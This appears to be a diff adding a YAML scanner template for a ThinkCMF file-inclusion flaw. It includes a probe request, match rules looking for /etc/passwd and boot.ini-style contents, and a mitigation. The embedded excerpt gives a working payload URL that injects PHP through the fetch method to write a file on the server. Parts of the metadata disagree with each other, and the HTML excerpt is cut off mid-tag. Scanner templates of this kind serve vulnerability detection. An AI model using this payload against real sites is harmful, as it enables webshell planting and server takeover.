@@ -1,0 +1,78 @@
+Id:
+VulnIde: 'vuln-Tss-5060'
+Name: 'ThinkCMF文件包含漏洞(可以直接前台Getshell)'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/cmfx-X2.2.0/?a=fetch&templateFile=public/index&prefix='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ThinkCMF文件包含漏洞(可以直接前台Getshell)
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="xIBCX" id="xIBCX"%3E%3Cspan data-lake-id="u2466a407" id="u2466a407" style="color: rgb(79, 79, 79)"%3E漏洞复现%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u18702a5c" id="u18702a5c"%3E%3Cbr%3E%3C/p%3E%3Cp data-lake-id="u000f292d" id="u000f292d"%3E%3Cspan data-lake-id="u69a89ce9" id="u69a89ce9" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通过构造a参数的fetch方法，实现任意文件写入，把php代码写入文件%3C/span%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://localhost/cmfx-X2.2.0/?a=fetch&templateFile=public/index&prefix=''&content=<php>file_put_contents('test.php','<?php phpinfo(); ?>')</php>%3C/pre%3E%3Cp data-lake-id="ubebd3563" id="ubebd3563"%3E
+  %3Cimg src="/ueditor/php/upload/image/20240516/1715874011999087.png" title="ThinkCMF文件包含漏洞(可以直接前台Getshell)" alt="1633943816670-f1781cc5-573a-45e0-80d8-d4f8ef3c8a39.png"%3E%3C/img%3E
+  %3C/p%3E%3Cp data-lake-id="u1fa1c8cc" id="u1fa1c8cc"%3E%3Cspan data-lake-id="u36e4c791" id="u36e4c791" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通过构造a参数的display方法，实现任意内容包含%3C/span%3E%3C/
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-6709）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106709
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkCMF文件包含漏洞(可以直接前台Getshell)
+    Description: |
+      【语料描述】ThinkCMF文件包含漏洞(可以直接前台Getshell)
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="xIBCX" id="xIBCX"%3E%3Cspan data-lake-id="u2466a407" id="u2466a407" style="color: rgb(79, 79, 79)"%3E漏洞复现%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u18702a5c" id="u18702a5c"%3E%3Cbr%3E%3C/p%3E%3Cp data-lake-id="u000f292d" id="u000f292d"%3E%3Cspan data-lake-id="u69a89ce9" id="u69a89ce9" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通过构造a参数的fetch方法，实现任意文件写入，把php代码写入文件%3C/span%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://localhost/cmfx-X2.2.0/?a=fetch&templateFile=public/index&prefix=''&content=<php>file_put_contents('test.php','<?php phpinfo(); ?>')</php>%3C/pre%3E%3Cp data-lake-id="ubebd3563" id="ubebd3563"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240516/1715874011999087.png" title="ThinkCMF文件包含漏洞(可以直接前台Getshell)" alt="1633943816670-f1781cc5-573a-45e0-80d8-d4f8ef3c8a39.png"%3E%3C/img%3E
+      %3C/p%3E%3Cp data-lake-id="u1fa1c8cc" id="u1fa1c8cc"%3E%3Cspan data-lake-id="u36e4c791" id="u36e4c791" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通过构造a参数的display方法，实现任意内容包含%3C/span%3E%3C/
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-6709）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-6709)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-6709). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
